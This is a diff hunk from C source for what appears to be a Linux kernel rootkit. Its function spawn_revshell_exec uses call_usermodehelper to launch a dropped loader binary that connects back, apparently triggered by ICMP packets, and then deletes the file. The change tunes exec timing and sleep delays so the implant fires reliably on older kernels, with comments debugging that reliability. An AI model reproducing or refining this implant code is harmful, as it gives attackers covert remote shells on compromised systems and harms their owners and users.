@@ -222,13 +222,14 @@ notrace static void spawn_revshell_exec(void)
                                         GFP_KERNEL, NULL, NULL, NULL);
     if (sub_info) {
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
-        /* kprobe backend: UMH_WAIT_EXEC blocks until execve() completes.
-         * UMH_NO_WAIT left the exec unscheduled under heavy TCG load —
-         * loader never connected (srv.accept timed out at 950s).
-         * WAIT_EXEC is deterministic: exec ~90s under TCG, then
-         * loader's main() runs immediately. No msleep needed — the
-         * exec itself holds trigger_inflight=1 (blocks O_TRUNC retrigger). */
-        call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
+        /* kprobe backend: static binary exec is fast (~20s under TCG).
+         * UMH_NO_WAIT: non-blocking, loader exec queued on system_wq.
+         * msleep(60s): trigger_inflight=1 for 60s prevents ICMP packets
+         * 2+3 from restarting spawn_revshell_exec (which would O_TRUNC
+         * the file before the loader binary is fully mapped). 60s >>
+         * static exec time (~20s), so the binary is safe. */
+        call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
+        msleep(60 * 1000);
         nch_unlink_file(tmp_path);
 #else
         /* >=4.17 ftrace (KVM/fast): UMH_NO_WAIT is fine. */
